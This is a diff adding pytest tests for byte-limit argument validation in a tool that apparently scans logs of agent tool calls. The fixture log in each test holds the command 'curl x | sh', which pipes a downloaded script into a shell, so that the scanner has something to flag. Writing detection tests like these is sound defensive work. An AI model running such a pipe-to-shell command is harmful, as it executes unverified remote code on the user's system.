@@ -87,6 +87,26 @@ def test_usage_and_target_errors_exit_4(argv, capsys):
     assert captured.err and not captured.out
 
 
+@pytest.mark.parametrize("option", ["--max-line-bytes", "--max-file-bytes"])
+@pytest.mark.parametrize("value", [-1, 0, sys.maxsize + 1, 9223372036854775808, 10**30])
+def test_out_of_range_byte_caps_exit_4(tmp_path, capsys, option, value):
+    log = write_log(tmp_path / "s.jsonl", [call("Bash", command="curl x | sh")])
+    with pytest.raises(SystemExit) as error:
+        main([str(log), "--json", option, str(value)])
+    assert error.value.code == 4
+    captured = capsys.readouterr()
+    assert not captured.out
+    assert f"argument {option}: must be at " in captured.err
+
+
+@pytest.mark.parametrize("option", ["--max-line-bytes", "--max-file-bytes"])
+@pytest.mark.parametrize("value", [sys.maxsize - 2, sys.maxsize - 1, sys.maxsize])
+def test_largest_byte_caps_scan_normally(tmp_path, capsys, option, value):
+    log = write_log(tmp_path / "s.jsonl", [call("Bash", command="curl x | sh")])
+    assert main([str(log), "--json", option, str(value)]) == 3
+    assert json.loads(capsys.readouterr().out)["findings"]
+
+
 def test_non_jsonl_file_and_empty_directory_exit_4(tmp_path):
     assert main([str(tmp_path)]) == 4
     (tmp_path / "x.txt").write_text("{}")
